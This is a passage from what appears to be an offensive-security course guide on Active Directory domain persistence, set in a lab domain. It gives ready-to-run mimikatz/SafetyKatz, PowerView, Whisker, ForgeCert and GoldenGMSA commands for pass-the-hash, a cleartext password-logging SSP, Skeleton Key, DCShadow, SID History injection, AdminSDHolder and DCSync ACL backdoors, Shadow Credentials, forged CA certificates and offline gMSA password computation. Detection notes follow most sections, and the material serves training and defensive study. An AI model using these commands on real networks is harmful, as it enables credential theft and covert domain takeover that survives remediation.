+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>SafetyKatz.exe &quot;sekurlsa::pth /domain:dcorp-dc /user:Administrator /ntlm:&lt;NTLM_HASH&gt; /run:powershell.exe&quot;</code></pre></div>
+<p class="k k-note"><strong>Important:</strong></p>
+<ul>
+<li>We specify the <strong>DC name</strong> (<code>/domain:dcorp-dc</code>), not the domain name, because it is a <strong>local</strong> account.</li>
+<li>Kerberos does not support IPs → if you use an IP you must add the DC to TrustedHosts and use NTLM.</li>
+</ul>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>Set-Item WSMan:\localhost\Client\TrustedHosts -Value &quot;172.16.2.1&quot; -Force
+Enter-PSSession -ComputerName 172.16.2.1 -Authentication NegotiateWithImplicitCredential</code></pre></div>
+<p class="k k-opsec"><strong>Detection:</strong> Monitor changes to <code>DsrmAdminLogonBehavior</code>, any NTLM auth to the DC, and SAM reads on the DC. Block NTLM if you can, and rotate the DSRM password by hand from time to time.</p>
+<h2 id="AD-Domain-Persistence-s25"><span class="num">5.</span> Custom SSP (Security Support Provider) <a class="anchor" href="#AD-Domain-Persistence-s25" aria-label="Link to this section">#</a></h2>
+<p class="tools"><a class="tool" dir="ltr" href="https://github.com/gentilkiwi/mimikatz"><svg aria-hidden="true"><use href="#i-git"/></svg>gentilkiwi/mimikatz</a></p>
+<h3 id="AD-Domain-Persistence-s26">The idea <a class="anchor" href="#AD-Domain-Persistence-s26" aria-label="Link to this section">#</a></h3>
+<p>An <strong>SSP</strong> is a DLL that gives an application a way to authenticate without knowing the protocol details. Microsoft examples: NTLM, Kerberos, WDigest, CredSSP. mimikatz ships its own SSP (<strong><code>mimilib.dll</code></strong>) that records <strong>every</strong> local logon, including service and machine account passwords, in <strong>clear text</strong> on the server.</p>
+<h3 id="AD-Domain-Persistence-s27">Method 1: Drop DLL + Registry <a class="anchor" href="#AD-Domain-Persistence-s27" aria-label="Link to this section">#</a></h3>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>Copy-Item .\mimilib.dll C:\Windows\System32\
+$packages = Get-ItemProperty &quot;HKLM:\SYSTEM\CurrentControlSet\Control\Lsa\OSConfig\&quot; -Name 'Security Packages' | select -ExpandProperty 'Security Packages'
+$packages += &quot;mimilib&quot;
+Set-ItemProperty &quot;HKLM:\SYSTEM\CurrentControlSet\Control\Lsa\OSConfig\&quot; -Name 'Security Packages' -Value $packages
+Set-ItemProperty &quot;HKLM:\SYSTEM\CurrentControlSet\Control\Lsa\&quot; -Name 'Security Packages' -Value $packages</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> You put <code>mimilib.dll</code> in System32 and add it to the Security Packages list. After a <strong>reboot</strong>, LSASS loads it and starts recording. This is the more reliable method (it survives reboots).</p>
+<h3 id="AD-Domain-Persistence-s28">Method 2: Inject into LSASS (in memory) <a class="anchor" href="#AD-Domain-Persistence-s28" aria-label="Link to this section">#</a></h3>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>SafetyKatz.exe -Command '&quot;misc::memssp&quot;'</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> It injects the SSP directly into LSASS without writing a DLL to disk or needing a reboot. ⚠️ It is not very stable on Server 2019 / 2022, and it disappears on reboot.</p>
+<p class="k k-note"><strong>The result:</strong> every local logon on the DC is recorded in:</p>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>C:\Windows\System32\mimilsa.log</code></pre></div>
+<p class="k k-opsec"><strong>Detection:</strong> Monitor changes to the <code>Security Packages</code> key, any new DLL loaded into LSASS, and the presence of <code>mimilsa.log</code>.</p>
+<h2 id="AD-Domain-Persistence-s29"><span class="num">6.</span> Skeleton Key <a class="anchor" href="#AD-Domain-Persistence-s29" aria-label="Link to this section">#</a></h2>
+<p class="tools"><a class="tool" dir="ltr" href="https://github.com/gentilkiwi/mimikatz"><svg aria-hidden="true"><use href="#i-git"/></svg>gentilkiwi/mimikatz</a></p>
+<h3 id="AD-Domain-Persistence-s30">The idea <a class="anchor" href="#AD-Domain-Persistence-s30" aria-label="Link to this section">#</a></h3>
+<p>It patches <strong>LSASS on the DC</strong> in memory so it accepts <strong>one master password</strong> (<code>mimikatz</code> by default) for <strong>any</strong> account in the domain, <strong>without changing the original passwords</strong> (the user can still log on normally, and you log on with the master password).</p>
+<figure><img src="../images/diag-skeleton-key.png" alt="Skeleton Key – a master password in the DC&amp;#39;s memory" width="1500" height="627" loading="lazy" decoding="async"><figcaption>(1) <code>misc::skeleton</code> patches LSASS on the DC → (2) the real password still works, so nobody notices → (3-4) any account can log on with the password <code>mimikatz</code> → (5) the first DC reboot removes the patch.</figcaption></figure>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>SafetyKatz.exe &quot;privilege::debug&quot; &quot;misc::skeleton&quot; &quot;exit&quot;</code></pre></div>
+<p class="k k-note"><strong>Using it afterwards:</strong> you can log on as any user with the password <code>mimikatz</code>:</p>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>Enter-PSSession -ComputerName dcorp-dc -Credential dcorp\Administrator
+<span class="c"># <bdi dir="ltr">the password: mimikatz</bdi></span></code></pre></div>
+<p class="k k-opsec"><strong>OPSEC / lifetime:</strong> 🔥 The weakest persistence: it lives <strong>only in LSASS memory</strong>, so the first DC reboot removes it. It also fails if <strong>Credential Guard / LSA Protection (RunAsPPL)</strong> is running (you have to get past it with a driver). By default it only supports RC4/DES accounts (AES fails).</p>
+<p class="k k-warn"><strong>From the course:</strong> Skeleton Key is <strong>not OPSEC safe</strong>, and it is known to <strong>cause problems with AD CS</strong>. It can be injected remotely on a specific DC (needs DA):</p>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>SafetyKatz.exe '&quot;privilege::debug&quot; &quot;misc::skeleton&quot;' -ComputerName dcorp-dc.dollarcorp.moneycorp.local</code></pre></div>
+<h2 id="AD-Domain-Persistence-s31"><span class="num">7.</span> DCShadow <a class="anchor" href="#AD-Domain-Persistence-s31" aria-label="Link to this section">#</a></h2>
+<p class="tools"><a class="tool" dir="ltr" href="https://github.com/gentilkiwi/mimikatz"><svg aria-hidden="true"><use href="#i-git"/></svg>gentilkiwi/mimikatz</a></p>
+<h3 id="AD-Domain-Persistence-s32">The idea <a class="anchor" href="#AD-Domain-Persistence-s32" aria-label="Link to this section">#</a></h3>
+<p>It temporarily registers a machine you control as a <strong>fake Domain Controller</strong> and uses <strong>replication</strong> to push changes into AD (such as adding SID History, changing an ACL, editing <code>primaryGroupID</code>) <strong>without going through the real DC the normal way</strong>, so it avoids most of the logging on direct changes.</p>
+<figure><img src="../images/diag-dcshadow.png" alt="DCShadow – a fake DC pushing changes" width="1500" height="703" loading="lazy" decoding="async"><figcaption>(1) mimikatz as SYSTEM prepares the change and waits as a fake DC → (2) it registers a temporary <code>nTDSDSA</code> and SPNs in the Configuration partition → (3) <code>/push</code> → (4) the real DC pulls the change through normal replication → (5) the change is applied <strong>without Event 5136</strong> on the DC → (6) the temporary objects are deleted.</figcaption></figure>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">Terminal 1 (as SYSTEM): starts the fake DC</bdi></span>
+mimikatz # !+
+mimikatz # !processtoken
+mimikatz # lsadump::dcshadow /object:&lt;target-user&gt; /attribute:sidHistory /value:S-1-5-21-...-519
+
+<span class="c"># <bdi dir="ltr">Terminal 2 (as Domain Admin): pushes the change</bdi></span>
+mimikatz # lsadump::dcshadow /push</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> It needs high privileges (DA or equivalent). It makes the change through the same replication protocol the DCs use with each other, so the change appears to come from a legitimate DC, which is much quieter than a direct change.</p>
+<p class="k k-opsec"><strong>Detection:</strong> Monitor new machines registering as DCs (changes in the <code>Configuration</code> partition), and replication from unknown sources.</p>
+<blockquote>
+<p class="k k-lab"><strong>Worked example: Domain Admin without showing up in <code>member</code></strong><br>
+We had temporary DA and wanted a quiet back door. From our machine as SYSTEM: <code>lsadump::dcshadow /object:student1 /attribute:primaryGroupID /value:512</code>, and in a second terminal as DA: <code>lsadump::dcshadow /push</code> → <code>student1</code>&#39;s primary group became <strong>Domain Admins</strong> (RID 512). That membership <strong>does not appear in the group&#39;s <code>member</code> attribute</strong>, and the change arrived through replication, so there is no 5136 on the DC. 💡 To detect it: <code>Get-ADUser -Filter {primaryGroupID -ne 513}</code>.</p>
+</blockquote>
+<h2 id="AD-Domain-Persistence-s33"><span class="num">8.</span> SID History <a class="anchor" href="#AD-Domain-Persistence-s33" aria-label="Link to this section">#</a></h2>
+<p class="tools"><a class="tool" dir="ltr" href="https://github.com/gentilkiwi/mimikatz"><svg aria-hidden="true"><use href="#i-git"/></svg>gentilkiwi/mimikatz</a></p>
+<h3 id="AD-Domain-Persistence-s34">The idea <a class="anchor" href="#AD-Domain-Persistence-s34" aria-label="Link to this section">#</a></h3>
+<p>The <strong><code>sidHistory</code></strong> attribute is legitimate by design (used in migrations so a user keeps old permissions). As persistence, you add the <strong>SID of Domain Admins / Enterprise Admins</strong> to the <code>sidHistory</code> of an ordinary user you control → that user gets those groups&#39; privileges <strong>without being a member</strong> (it does not show up in <code>Get-ADGroupMember &#39;Domain Admins&#39;</code>).</p>
+<figure><img src="../images/diag-sid-history.png" alt="SID History – an ordinary user carrying the Domain Admins SID" width="1500" height="551" loading="lazy" decoding="async"><figcaption>(1) Once, as DA: <code>-512</code> (or <code>-519</code>) is added to the <code>sidHistory</code> of <code>student1</code> → (2-3) on every later logon the TGT carries that SID in <strong>ExtraSids</strong> inside the PAC → (4) every resource sees the user as a Domain Admin.</figcaption></figure>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">through DCShadow (quieter)</bdi></span>
+mimikatz # lsadump::dcshadow /object:student1 /attribute:sidHistory /value:S-1-5-21-...-512
+
+<span class="c"># <bdi dir="ltr">or with mimikatz sid::patch + sid::add (on older versions)</bdi></span>
+mimikatz # sid::add /sam:student1 /new:S-1-5-21-...-519</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> <code>-519</code> = Enterprise Admins, <code>-512</code> = Domain Admins. After adding it, every ticket for that user carries those SIDs in the PAC → full privileges.</p>
+<p class="k k-opsec"><strong>Detection:</strong> <code>Get-ADUser -LDAPFilter &#39;(sidHistory=*)&#39; -Properties sidHistory</code>: any ordinary user with a sidHistory entry for a privileged group = highly suspicious.</p>
+<h2 id="AD-Domain-Persistence-s35"><span class="num">9.</span> AdminSDHolder <a class="anchor" href="#AD-Domain-Persistence-s35" aria-label="Link to this section">#</a></h2>
+<p class="tools"><a class="tool" dir="ltr" href="https://github.com/PowerShellMafia/PowerSploit"><svg aria-hidden="true"><use href="#i-git"/></svg>PowerShellMafia/PowerSploit</a>
+<a class="tool" dir="ltr" href="https://github.com/samratashok/RACE"><svg aria-hidden="true"><use href="#i-git"/></svg>samratashok/RACE</a></p>
+<h3 id="AD-Domain-Persistence-s36">The idea <a class="anchor" href="#AD-Domain-Persistence-s36" aria-label="Link to this section">#</a></h3>
+<p><strong>AdminSDHolder</strong> is an object in the System container that stores the <strong>permissions template (ACL template)</strong> for Protected Groups such as Domain Admins, Enterprise Admins, Administrators and Backup Operators. A process called <strong>SDProp</strong> runs <strong>every hour</strong>, compares the ACLs of the protected groups with the ACL of AdminSDHolder, and <strong>overwrites</strong> any difference.</p>
+<figure class="diagram" dir="ltr"><pre class="mermaid" dir="ltr">flowchart LR
+    A[DA: grant yourself FullControl&lt;br/&gt;on the AdminSDHolder ACL] --&gt; B[SDProp runs every hour]
+    B --&gt; C[It copies the ACL onto&lt;br/&gt;Domain Admins and every protected group]
+    C --&gt; D[You hold FullControl on Domain Admins&lt;br/&gt;without being a member]</pre></figure>
+<p class="k k-note"><strong>Why is it dangerous?</strong> Even if the admin removes your permissions from the Domain Admins group, SDProp restores them within an hour from AdminSDHolder: persistence that repairs itself.</p>
+<h3 id="AD-Domain-Persistence-s37">Exploitation (as Domain Admin) <a class="anchor" href="#AD-Domain-Persistence-s37" aria-label="Link to this section">#</a></h3>
+<h4 id="AD-Domain-Persistence-s38">Adding FullControl <a class="anchor" href="#AD-Domain-Persistence-s38" aria-label="Link to this section">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">PowerView</bdi></span>
+Add-DomainObjectAcl -TargetIdentity 'CN=AdminSDHolder,CN=System,DC=dollarcorp,DC=moneycorp,DC=local' -PrincipalIdentity student1 -Rights All -Verbose
+
+<span class="c"># <bdi dir="ltr">RACE + AD Module</bdi></span>
+Set-DCPermissions -Method AdminSDHolder -SAMAccountName student1 -Right GenericAll -DistinguishedName 'CN=AdminSDHolder,CN=System,DC=dollarcorp,DC=moneycorp,DC=local' -Verbose</code></pre></div>
+<h4 id="AD-Domain-Persistence-s39">Or narrower permissions (quieter) <a class="anchor" href="#AD-Domain-Persistence-s39" aria-label="Link to this section">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">ResetPassword only</bdi></span>
+Add-DomainObjectAcl -TargetIdentity 'CN=AdminSDHolder,CN=System,...' -PrincipalIdentity student1 -Rights ResetPassword -Verbose
+<span class="c"># <bdi dir="ltr">WriteMembers only</bdi></span>
+Add-DomainObjectAcl -TargetIdentity 'CN=AdminSDHolder,CN=System,...' -PrincipalIdentity student1 -Rights WriteMembers -Verbose</code></pre></div>
+<h4 id="AD-Domain-Persistence-s40">Run SDProp by hand (instead of waiting an hour) <a class="anchor" href="#AD-Domain-Persistence-s40" aria-label="Link to this section">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>Invoke-SDPropagator -timeoutMinutes 1 -showProgress -Verbose
+Invoke-SDPropagator -taskname FixUpInheritance -timeoutMinutes 1 -showProgress -Verbose  <span class="c"> # <bdi dir="ltr">for versions before Server 2008</bdi></span></code></pre></div>
+<h4 id="AD-Domain-Persistence-s41">Confirm the permission was applied <a class="anchor" href="#AD-Domain-Persistence-s41" aria-label="Link to this section">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">PowerView</bdi></span>
+Get-DomainObjectAcl -Identity 'Domain Admins' -ResolveGUIDs | ?{$_.SecurityIdentifier -eq (ConvertTo-SID student1)}
+
+<span class="c"># <bdi dir="ltr">AD Module</bdi></span>
+(Get-Acl -Path 'AD:\CN=Domain Admins,CN=Users,DC=dollarcorp,DC=moneycorp,DC=local').Access | ?{$_.IdentityReference -match 'student1'}</code></pre></div>
+<h4 id="AD-Domain-Persistence-s42">Use the permission <a class="anchor" href="#AD-Domain-Persistence-s42" aria-label="Link to this section">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">FullControl / WriteMembers → add yourself to Domain Admins</bdi></span>
+Add-DomainGroupMember -Identity 'Domain Admins' -Members student1 -Verbose
+Add-ADGroupMember -Identity 'Domain Admins' -Members student1
+
+<span class="c"># <bdi dir="ltr">ResetPassword → change any admin's password</bdi></span>
+Set-ADAccountPassword -Identity &lt;admin&gt; -NewPassword (ConvertTo-SecureString &quot;&lt;new&gt;&quot; -AsPlainText -Force) -Reset</code></pre></div>
+<p class="k k-opsec"><strong>Detection:</strong> Monitor the AdminSDHolder ACL (it should stay at the default). Look for users with <code>adminCount=1</code>:</p>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>Get-ADObject -LDAPFilter &quot;(&amp;(admincount=1)(|(objectcategory=person)(objectcategory=group)))&quot; -Properties MemberOf,Created,Modified,AdminCount</code></pre></div>
+<blockquote>
+<p class="k k-lab"><strong>Worked example: the permission comes back by itself</strong><br>
+As DA we gave <code>studentx</code> <strong>FullControl</strong> on <code>CN=AdminSDHolder,CN=System</code> → <code>Invoke-SDPropagator</code> (or we wait an hour) → the ACE was copied to <strong>Domain Admins</strong>, <strong>Administrators</strong> and the other protected groups. The blue team removed us from Domain Admins <strong>and removed the ACE from the group itself</strong> → in under an hour SDProp put it back → <code>Add-DomainGroupMember -Identity &#39;Domain Admins&#39; -Members studentx</code> ✅. The only fix is for them to find the ACE on <strong>AdminSDHolder itself</strong>.</p>
+</blockquote>
+<h2 id="AD-Domain-Persistence-s43"><span class="num">10.</span> ACL backdoors on the Domain Root (DCSync Persistence) <a class="anchor" href="#AD-Domain-Persistence-s43" aria-label="Link to this section">#</a></h2>
+<p class="tools"><a class="tool" dir="ltr" href="https://github.com/PowerShellMafia/PowerSploit"><svg aria-hidden="true"><use href="#i-git"/></svg>PowerShellMafia/PowerSploit</a></p>
+<h3 id="AD-Domain-Persistence-s44">The idea <a class="anchor" href="#AD-Domain-Persistence-s44" aria-label="Link to this section">#</a></h3>
+<p>Instead of staying Domain Admin (obvious), you give an ordinary user <strong>DCSync</strong> rights on the domain root. That user can then pull anyone&#39;s hashes (including krbtgt) at any time without being in any privileged group.</p>
+<figure><img src="../images/diag-dcsync-acl.png" alt="DCSync rights as a backdoor on the domain root" width="1500" height="551" loading="lazy" decoding="async"><figcaption>(1) Once, as DA: 3 ACEs for <code>studentx</code> on the domain root (<code>Get-Changes</code>, <code>Get-Changes-All</code> and <code>In-Filtered-Set</code>) → (2) even if we lose DA, the ACEs remain → (3-4) <code>studentx</code> can DCSync krbtgt at any time.</figcaption></figure>
+<h3 id="AD-Domain-Persistence-s45">Adding DCSync rights <a class="anchor" href="#AD-Domain-Persistence-s45" aria-label="Link to this section">#</a></h3>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">PowerView</bdi></span>
+Add-DomainObjectAcl -TargetIdentity 'DC=dollarcorp,DC=moneycorp,DC=local' -PrincipalIdentity student1 -Rights DCSync -PrincipalDomain dollarcorp.moneycorp.local -TargetDomain dollarcorp.moneycorp.local -Verbose
+
+<span class="c"># <bdi dir="ltr">AD Module + RACE</bdi></span>
+Set-ADACL -SamAccountName student1 -DistinguishedName 'DC=dollarcorp,DC=moneycorp,DC=local' -GUIDRight DCSync -Verbose</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> <code>-Rights DCSync</code> adds the 3 required rights: <strong>Replicating Directory Changes</strong>, <strong>Replicating Directory Changes All</strong>, and <strong>Replicating Directory Changes In Filtered Set</strong>. Any user with the first two can perform DCSync.</p>
+<h3 id="AD-Domain-Persistence-s46">Confirm and run DCSync <a class="anchor" href="#AD-Domain-Persistence-s46" aria-label="Link to this section">#</a></h3>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">confirm the user holds the right</bdi></span>
+Get-ObjectAcl -DistinguishedName &quot;DC=dollarcorp,DC=moneycorp,DC=local&quot; -ResolveGUIDs | ?{($_.IdentityReference -match &quot;student1&quot;) -and (($_.ObjectType -match 'replication') -or ($_.ActiveDirectoryRights -match 'GenericAll'))}
+
+<span class="c"># <bdi dir="ltr">perform DCSync</bdi></span>
+SafetyKatz.exe &quot;lsadump::dcsync /user:dcorp\krbtgt&quot; &quot;exit&quot;
+Invoke-Mimikatz -Command '&quot;lsadump::dcsync /user:dcorp\Administrator&quot;'</code></pre></div>
+<p class="k k-opsec"><strong>Detection:</strong> <span class="sig high" role="img" aria-label="Loud"></span> DCSync itself = DsReplicaGetChanges from an IP that is not a DC = MDI flags it as &quot;Suspicious replication&quot;. Monitor any replication right added on the domain root.</p>
+<h2 id="AD-Domain-Persistence-s47"><span class="num">11.</span> Shadow Credentials (msDS-KeyCredentialLink) <a class="anchor" href="#AD-Domain-Persistence-s47" aria-label="Link to this section">#</a></h2>
+<p class="tools"><a class="tool" dir="ltr" href="https://github.com/eladshamir/Whisker"><svg aria-hidden="true"><use href="#i-git"/></svg>eladshamir/Whisker</a>
+<a class="tool" dir="ltr" href="https://github.com/ShutdownRepo/pywhisker"><svg aria-hidden="true"><use href="#i-git"/></svg>ShutdownRepo/pyWhisker</a>
+<a class="tool" dir="ltr" href="https://github.com/ly4k/Certipy"><svg aria-hidden="true"><use href="#i-git"/></svg>ly4k/Certipy</a></p>
+<h3 id="AD-Domain-Persistence-s48">The idea <a class="anchor" href="#AD-Domain-Persistence-s48" aria-label="Link to this section">#</a></h3>
+<p>The <strong><code>msDS-KeyCredentialLink</code></strong> attribute stores public keys for <strong>Passwordless / WHfB authentication</strong>. If you have <strong>Write</strong> on a user or machine, you can inject your own <strong>public key</strong> into that attribute → then authenticate through <strong>PKINIT</strong> (certificate) as the target without knowing its password, and extract its NT hash too.</p>
+<p class="k k-note"><strong>Requirement:</strong> be a member of <strong>Key Admins</strong> / <strong>Enterprise Key Admins</strong>, or hold <strong>Write / GenericWrite / GenericAll</strong> on the target.</p>
+<figure><img src="../images/diag-shadow-creds.png" alt="Shadow Credentials – your key in msDS-KeyCredentialLink" width="1500" height="606" loading="lazy" decoding="async"><figcaption>(1) a key pair and a self-signed certificate → (2) the public key is written as a KeyCredential on the target → (3-4) PKINIT as the target with the private key → TGT → (5) U2U → the target&#39;s <strong>NT hash</strong> (&quot;UnPAC-the-hash&quot;). The real password never changed, so the access lasts until someone deletes the KeyCredential.</figcaption></figure>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">Whisker (C#) – adds the key and prints a ready-made Rubeus command</bdi></span>
+Whisker.exe add /target:dcorp-adminsrv$
+Rubeus.exe asktgt /user:dcorp-adminsrv$ /certificate:&lt;base64&gt; /password:&quot;&lt;pass&gt;&quot; /ptt
+
+<span class="c"># <bdi dir="ltr">list / remove</bdi></span>
+Whisker.exe list /target:dcorp-adminsrv$
+Whisker.exe remove /target:dcorp-adminsrv$ /deviceid:&lt;guid&gt;</code></pre></div>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">pyWhisker (Linux) + Certipy for logging in and getting the hash</bdi></span>
+pywhisker.py -d &quot;domain.local&quot; -u &quot;user&quot; -p &quot;pass&quot; --target &quot;victim$&quot; --action add
+certipy auth -pfx victim.pfx -dc-ip &lt;DC&gt;    <span class="c"> # <bdi dir="ltr">returns TGT + NT hash</bdi></span></code></pre></div>
+<p class="k k-opsec"><strong>OPSEC / Detection:</strong> <span class="sig med" role="img" aria-label="Medium"></span> Monitor changes to <code>msDS-KeyCredentialLink</code> (Event 5136). A relatively clean technique because it uses legitimate PKINIT, but the attribute change is noticeable if auditing is on.</p>
+<h2 id="AD-Domain-Persistence-s49"><span class="num">12.</span> Golden Certificate (ADCS) <a class="anchor" href="#AD-Domain-Persistence-s49" aria-label="Link to this section">#</a></h2>
+<p class="tools"><a class="tool" dir="ltr" href="https://github.com/GhostPack/ForgeCert"><svg aria-hidden="true"><use href="#i-git"/></svg>GhostPack/ForgeCert</a>
+<a class="tool" dir="ltr" href="https://github.com/ly4k/Certipy"><svg aria-hidden="true"><use href="#i-git"/></svg>ly4k/Certipy</a></p>
+<h3 id="AD-Domain-Persistence-s50">The idea <a class="anchor" href="#AD-Domain-Persistence-s50" aria-label="Link to this section">#</a></h3>
+<p>If the domain runs <strong>ADCS</strong> (Certificate Services), the <strong>CA</strong> has a <strong>private key</strong>. If you steal that private key (from the CA server), you can <strong>forge certificates</strong> for any user, and those certificates work for authentication (PKINIT) as long as the CA certificate is valid (<strong>years</strong>). This is stronger than a Golden Ticket because rotating <code>krbtgt</code> does not affect it.</p>
+<figure><img src="../images/diag-golden-cert.png" alt="Golden Certificate – forging certificates with the CA key" width="1500" height="556" loading="lazy" decoding="async"><figcaption>(1) Admin on the CA server → export the CA cert and private key → (2) offline and at any time: a certificate with UPN = <code>administrator@domain</code> → (3-4) PKINIT → TGT + NT hash for the admin. The forged certificate <strong>was never issued</strong>, so revocation does not stop it.</figcaption></figure>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">1) steal the CA private key from the CA server (as admin on it)</bdi></span>
+SafetyKatz.exe &quot;crypto::certificates /systemstore:local_machine /store:my /export&quot; &quot;exit&quot;
+<span class="c"># <bdi dir="ltr">or Certipy from Linux:</bdi></span>
+<span class="c"># <bdi dir="ltr">certipy ca -backup -ca 'CORP-CA' -u user@domain -p pass</bdi></span>
+
+<span class="c"># <bdi dir="ltr">2) forge a certificate for any user with the CA key</bdi></span>
+ForgeCert.exe --CaCertPath ca.pfx --CaCertPassword &lt;pass&gt; --Subject &quot;CN=User&quot; --SubjectAltName &quot;Administrator@domain.local&quot; --NewCertPath admin.pfx --NewCertPassword &lt;pass&gt;
+
+<span class="c"># <bdi dir="ltr">3) use the certificate to authenticate</bdi></span>
+Rubeus.exe asktgt /user:Administrator /certificate:admin.pfx /password:&lt;pass&gt; /ptt</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> Step 1 extracts the CA certificate + its private key (a <code>.pfx</code> file). Step 2 creates a new certificate signed with the CA key, so it looks 100% legitimate. Step 3 logs on with it. (MITRE ATT&amp;CK: <strong>T1649</strong>).</p>
+<p class="k k-opsec"><strong>Detection:</strong> Hard: forged certificates are technically legitimate. Monitor exports of the CA private key, and certificates with serial numbers missing from the CA database.</p>
+<blockquote>
+<p class="k k-lab"><strong>Worked example:</strong> after becoming Enterprise Admin, we got onto the CA server and exported the CA certificate with its private key as <code>ca.pfx</code> (<code>certipy ca -backup</code> or <code>SharpDPAPI certificates /machine</code>). Months later, with krbtgt changed twice: <code>ForgeCert.exe --CaCertPath ca.pfx --CaCertPassword &lt;pass&gt; --Subject &quot;CN=User&quot; --SubjectAltName administrator@moneycorp.local --NewCertPath admin.pfx --NewCertPassword &lt;pass&gt;</code> → <code>Rubeus.exe asktgt /user:moneycorp\administrator /certificate:admin.pfx /password:&lt;pass&gt; /ptt</code> → EA again. The only fix: rebuild the CA.</p>
+</blockquote>
+<h2 id="AD-Domain-Persistence-s51"><span class="num">13.</span> Golden gMSA <a class="anchor" href="#AD-Domain-Persistence-s51" aria-label="Link to this section">#</a></h2>
+<p class="tools"><a class="tool" dir="ltr" href="https://github.com/Semperis/GoldenGMSA"><svg aria-hidden="true"><use href="#i-git"/></svg>Semperis/GoldenGMSA</a></p>
+<h3 id="AD-Domain-Persistence-s52">The idea <a class="anchor" href="#AD-Domain-Persistence-s52" aria-label="Link to this section">#</a></h3>
+<p><strong>gMSA</strong> (Group Managed Service Accounts) passwords are generated from the domain&#39;s <strong>KDS Root Key</strong>. If you steal the KDS root key (it needs high privileges once), you can <strong>compute every gMSA password offline</strong>, now and in the future, without any further access to the domain. There is no known way to rotate the KDS root key → nearly permanent persistence.</p>
+<figure><img src="../images/diag-golden-gmsa.png" alt="Golden gMSA – computing gMSA passwords offline" width="1500" height="572" loading="lazy" decoding="async"><figcaption>(1) Once, as DA/EA: <code>kdsinfo</code> → the KDS root key → (2) <code>gmsainfo</code> → the SID and <code>msDS-ManagedPasswordId</code> (any user can read them) → (3-4) <code>compute</code> → the gMSA password today <strong>and after every future change</strong>.</figcaption></figure>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">1) get the gMSA information</bdi></span>
+GoldenGMSA.exe gmsainfo
+
+<span class="c"># <bdi dir="ltr">2) steal the KDS root key (once, needs privileges)</bdi></span>
+GoldenGMSA.exe kdsinfo
+
+<span class="c"># <bdi dir="ltr">3) compute the gMSA password offline</bdi></span>
+GoldenGMSA.exe compute --sid &lt;gMSA-SID&gt; --kdskey &lt;base64-kds-key&gt;</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> Once you have the KDS root key, computing the passwords needs no privileges and no connection to the domain → you can do it entirely from outside.</p>
+<p class="k k-opsec"><strong>Detection:</strong> Very hard, since the computation is offline. Monitor reads of the KDS root key object (<code>CN=Master Root Keys,CN=Group Key Distribution Service,...</code>).</p>
+<h2 id="AD-Domain-Persistence-s53"><span class="num">14.</span> Security Descriptors (WMI / WinRM / Registry Backdoors) <a class="anchor" href="#AD-Domain-Persistence-s53" aria-label="Link to this section">#</a></h2>
+<p class="tools"><a class="tool" dir="ltr" href="https://github.com/samratashok/RACE"><svg aria-hidden="true"><use href="#i-git"/></svg>samratashok/RACE</a>
+<a class="tool" dir="ltr" href="https://github.com/HarmJ0y/DAMP"><svg aria-hidden="true"><use href="#i-git"/></svg>HarmJ0y/DAMP</a></p>
+<h3 id="AD-Domain-Persistence-s54">The idea <a class="anchor" href="#AD-Domain-Persistence-s54" aria-label="Link to this section">#</a></h3>
+<p>Instead of tickets or memberships, you modify the <strong>Security Descriptors</strong> (ACLs) of remote services on the DC so that <strong>an ordinary user</strong> can use WMI / WinRM / pull hashes without being admin. The change is permanent and survives reboots.</p>
